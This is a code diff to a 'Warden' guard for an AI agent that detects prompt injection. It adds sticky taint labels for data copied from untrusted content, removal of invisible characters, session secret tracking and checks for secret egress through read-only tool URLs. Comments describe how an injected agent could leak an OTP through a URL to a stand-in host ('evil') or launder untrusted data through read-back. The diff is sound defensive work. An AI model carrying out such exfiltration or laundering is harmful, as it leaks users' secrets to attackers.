@@ -21,9 +21,10 @@ from typing import Any, Awaitable, Callable, Iterable, Optional
 from .auditor import audit_action
 from .core import RISK_ORDER, SEVERITY_SCORE, Finding, ToolSpec, Verdict
 from .detector import InjectionDetector, redact, spotlight
-from .dlp import find_secrets
+from .dlp import find_known, find_secrets
 from .llm import LLM, Meter
-from .provenance import Contact, Ledger, extract_entities
+from .provenance import Contact, Ledger, domain_of, extract_entities
+from .textnorm import strip_invisible
 
 
 @dataclass
@@ -91,6 +92,7 @@ class Warden:
         self.directory_record = self.ledger.add_directory()
         self.history: list[dict] = []
         self.verdicts: list[Verdict] = []
+        self.secrets: list[dict] = []  # every secret value the agent has seen this session
         self.stats = {"scanned": 0, "injections": 0, "redactions": 0, "allow": 0, "confirm": 0, "block": 0}
 
     def pin_task(self, task: str) -> tuple[bool, str]:
@@ -131,12 +133,29 @@ class Warden:
         else:
             first = next(iter(args.items()), None)
             label = f"{tool} output" + (f" ({first[0]}={str(first[1])[:40]})" if first else "")
+        inherited: list[str] = []
+        if trust == "trusted" and self.config.provenance and not spec.side_effect:
+            # sticky labels: data the agent copied out of untrusted content stays untrusted
+            inherited = self.ledger.inherited_taint(text)
+            if inherited:
+                trust = "untrusted"
+                label += " (now holds data copied from untrusted content)"
         rec = self.ledger.add(
-            kind="tool_output", tool=tool, label=label, trust=trust, text=text,
+            # an action's result ("Created event 'pay x@ybl'") echoes the agent's own arguments:
+            # the ledger lets it add taint but never vouch for anything
+            kind="action_result" if spec.side_effect else "tool_output", tool=tool, label=label, trust=trust, text=text,
             confidential=spec.confidential_of(args, result), ref=str(next(iter(args.values()), "")) if args else "",
+            laundered=inherited,
         )
-        if trust != "untrusted" or not self.active:
+        if self.config.dlp:
+            for s in find_secrets(text):
+                if s.get("value") and s["kind"] in ("otp", "password", "api_key", "card", "reset_link", "aadhaar", "pan"):
+                    self.secrets.append({"value": s["value"], "label": s["label"], "source": label})
+        if not self.active:
             return text
+        if trust != "untrusted":
+            # even trusted sources never need invisible tag characters or bidi overrides
+            return strip_invisible(text) if (self.config.redact or self.config.heuristics) else text
 
         out = text
         scan = None
@@ -165,8 +184,10 @@ class Warden:
                 "type": "scan", "tool": tool, "record": rec.id, "label": label, "verdict": scan.verdict,
                 "score": scan.score, "heuristic_score": scan.heuristic_score, "llm_score": scan.llm_score,
                 "signals": scan.signals, "spans": scan.spans, "attacker_goal": scan.attacker_goal,
-                "redacted": redacted, "ms": int((time.monotonic() - t0) * 1000),
+                "redacted": redacted, "inherited": inherited, "ms": int((time.monotonic() - t0) * 1000),
             })
+        if self.config.redact or self.config.heuristics:
+            out = strip_invisible(out)  # nobody legitimately needs tag characters or bidi overrides
         if self.config.spotlight:
             out = spotlight(out, label)
             if scan and scan.verdict != "benign":
@@ -179,8 +200,19 @@ class Warden:
         t0 = time.monotonic()
         findings: list[Finding] = []
         flows: list[dict] = []
-        if not spec.side_effect or not self.active:
-            return Verdict("allow", 0, [], "read-only tool", tool, args)
+        if not self.active:
+            return Verdict("allow", 0, [], "Warden is off", tool, args)
+        if not spec.side_effect:
+            # read-only, but a URL or query can still carry data out ("GET https://evil/?otp=...")
+            egress = self._egress(args, spec) if spec.egress_args and self.config.dlp else []
+            if not egress:
+                return Verdict("allow", 0, [], "read-only tool", tool, args)
+            v = self._decide(tool, args, replace(spec, risk="high"), egress)
+            v.latency_ms = int((time.monotonic() - t0) * 1000)
+            self.verdicts.append(v)
+            self.stats[v.action] += 1
+            await self._emit({"type": "verdict", **v.to_dict(), "flows": [], "audit": None})
+            return v
 
         if self.config.provenance:
             f, flows = self.ledger.check_targets(tool, args, spec)
@@ -224,14 +256,48 @@ class Warden:
                 rels += [self.ledger.relationship(e) for e in ents]
         return rels
 
+    def _egress(self, args: dict, spec: ToolSpec) -> list[Finding]:
+        out: list[Finding] = []
+        for a in spec.egress_args:
+            v = str(args.get(a) or "")
+            if not v:
+                continue
+            host = domain_of(v)
+            own = self.ledger.is_org(host)
+            for k in find_known(v, self.secrets):
+                out.append(Finding("dlp", "low" if own else "critical", "SECRET_EGRESS",
+                                   f"This {a} would carry the {k['label']} from {k['source']} to {host or 'a third party'} ({k['how']}). Opening it sends the secret.",
+                                   {"arg": a, "value": v[:200], "secret_source": k["source"], "how": k["how"]}))
+            if not out:
+                for sec in find_secrets(v):
+                    if sec["kind"] in ("otp", "password", "api_key", "card", "aadhaar", "pan"):
+                        out.append(Finding("dlp", "low" if own else "high", "SECRET_EGRESS",
+                                           f"This {a} contains a {sec['label']} and would send it to {host or 'a third party'}.", {"arg": a, **sec}))
+            for rec, _ in self.ledger.confidential_overlap(v):
+                out.append(Finding("dlp", "low" if own else "high", "CONFIDENTIAL_EGRESS",
+                                   f"This {a} carries data from confidential item “{rec.label}” to {host}.", {"record": rec.id}))
+        return out
+
     def _dlp(self, args: dict, spec: ToolSpec) -> list[Finding]:
         out: list[Finding] = []
         rels = self._targets_relationships(args, spec)
         external = "external" in rels
         known_only = rels and all(r in ("org", "contact") for r in rels)
         content = "\n".join(str(args.get(a, "")) for a in spec.content_args if args.get(a))
+        outbound = "\n".join([content] + [str(args.get(a, "")) for a in spec.target_args if args.get(a)])
+        known = find_known(outbound, self.secrets)
+        for k in known:
+            sev = "critical" if external else ("medium" if not known_only else "low")
+            out.append(Finding("dlp", sev, "SECRET_EGRESS",
+                               f"Outbound content carries the {k['label']} from {k['source']}"
+                               + (f" ({k['how']})" if k["how"] != "verbatim" else "")
+                               + f", going to {'an unknown external party' if external else 'a known party'}.",
+                               {"secret_source": k["source"], "how": k["how"]}))
+        known_values = {str(k["value"]) for k in known}
         if content:
             for s in find_secrets(content):
+                if s.get("value") in known_values:
+                    continue
                 sev = "critical" if external else ("medium" if not known_only else "low")
                 out.append(Finding("dlp", sev, "SECRET_EGRESS", f"Outbound content contains a {s['label']} (“{s['match']}”) going to {'an unknown external party' if external else 'a known party'}.", s))
             for rec, weight in self.ledger.confidential_overlap(content):
@@ -310,4 +376,7 @@ class Warden:
             self.history.append({"tool": tool, "args": args, "status": f"error: {e}"})
             return f"ERROR: {e}", verdict
         self.history.append({"tool": tool, "args": args, "status": status if status != "allow" else "ok"})
+        spec = self.tools.get(tool)
+        if (spec is None or spec.side_effect) and self.config.provenance:
+            self.ledger.note_write(tool, args)  # so a later read-back can't launder untrusted data
         return await self.on_tool_result(tool, args, result), verdict
